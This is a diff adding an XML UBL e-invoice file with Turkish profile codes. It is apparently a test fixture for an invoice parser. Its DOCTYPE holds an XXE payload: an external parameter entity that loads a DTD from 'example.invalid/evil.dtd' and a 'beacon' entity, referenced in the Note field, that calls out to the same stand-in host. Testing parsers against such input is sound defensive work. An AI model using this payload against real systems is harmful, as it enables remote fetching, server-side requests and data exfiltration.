@@ -1,0 +1,12 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE Invoice [
+	<!ENTITY % remote SYSTEM "http://example.invalid/evil.dtd">
+	%remote;
+	<!ENTITY beacon SYSTEM "http://example.invalid/beacon">
+]>
+<Invoice xmlns="urn:oasis:names:specification:ubl:schema:xsd:Invoice-2" xmlns:cbc="urn:oasis:names:specification:ubl:schema:xsd:CommonBasicComponents-2">
+	<cbc:UBLVersionID>2.1</cbc:UBLVersionID>
+	<cbc:ProfileID>TEMELFATURA</cbc:ProfileID>
+	<cbc:InvoiceTypeCode>SATIS</cbc:InvoiceTypeCode>
+	<cbc:Note>&beacon;</cbc:Note>
+</Invoice>
